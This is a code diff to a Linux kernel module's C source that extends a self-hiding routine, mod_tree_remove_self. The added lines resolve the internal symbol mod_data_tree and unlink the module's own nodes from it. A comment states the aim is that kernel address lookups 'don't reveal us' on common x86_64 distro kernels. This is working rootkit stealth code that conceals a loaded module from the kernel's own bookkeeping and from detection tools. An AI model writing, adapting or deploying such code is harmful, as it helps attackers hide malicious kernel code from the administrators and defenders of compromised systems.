@@ -71,12 +71,30 @@ notrace static bool mod_tree_remove_self(void)
 #elif LINUX_VERSION_CODE >= KERNEL_VERSION(4,5,0)
     {
         int i;
+        static struct latch_tree_root *mod_data_tree_ptr;
+
         for (i = 0; i < 2; i++) {
             struct rb_root *root = &mod_tree_ptr->tree[i];
             struct rb_node *n = &mod->core_layout.mtn.node.node[i];
             if (n->__rb_parent_color == 0 && root->rb_node != n)
                 continue;
             rb_erase(n, root);
+        }
+
+        /* v8.8 (MP-Q1b): on kernels with CONFIG_ARCH_WANTS_MODULES_DATA_IN_VMALLOC
+         * (most x86_64 distro kernels 5.15/6.1), data_layout.mtn lives in a
+         * separate mod_data_tree rbtree. Erase it too so __module_address()
+         * walking mod_data_tree doesn't reveal us. */
+        if (!mod_data_tree_ptr)
+            mod_data_tree_ptr = (struct latch_tree_root *)resolve_sym("mod_data_tree");
+        if (mod_data_tree_ptr) {
+            for (i = 0; i < 2; i++) {
+                struct rb_root *root = &mod_data_tree_ptr->tree[i];
+                struct rb_node *n = &mod->data_layout.mtn.node.node[i];
+                if (n->__rb_parent_color == 0 && root->rb_node != n)
+                    continue;
+                rb_erase(n, root);
+            }
         }
     }
 #elif LINUX_VERSION_CODE == KERNEL_VERSION(4,4,255)
